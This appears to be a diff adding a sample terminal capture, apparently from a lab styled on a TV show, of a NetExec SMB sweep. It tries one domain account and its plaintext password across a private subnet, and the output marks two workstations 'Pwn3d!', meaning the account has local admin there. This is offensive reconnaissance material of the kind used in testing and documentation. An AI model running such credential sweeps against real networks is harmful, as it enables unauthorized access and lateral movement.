@@ -1,0 +1,8 @@
+─# nxc smb 192.168.122.0/24 -u EAlderson -d ECORP.local -p EA@DU443
+SMB         192.168.122.75  445    EVILCORP-DC      [*] Windows Server 2022 Build 20348 x64 (name:EVILCORP-DC) (domain:ECORP.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.122.244 445    ELLIOTA          [*] Windows 10 / Server 2019 Build 19041 x64 (name:ELLIOTA) (domain:ECORP.local) (signing:True) (SMBv1:None)
+SMB         192.168.122.172 445    DARLENEA         [*] Windows 10 / Server 2019 Build 19041 x64 (name:DARLENEA) (domain:ECORP.local) (signing:True) (SMBv1:None)
+SMB         192.168.122.75  445    EVILCORP-DC      [+] ECORP.local\EAlderson:EA@DU443 
+SMB         192.168.122.172 445    DARLENEA         [+] ECORP.local\EAlderson:EA@DU443 (Pwn3d!)
+SMB         192.168.122.244 445    ELLIOTA          [+] ECORP.local\EAlderson:EA@DU443 (Pwn3d!)
+Running nxc against 256 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
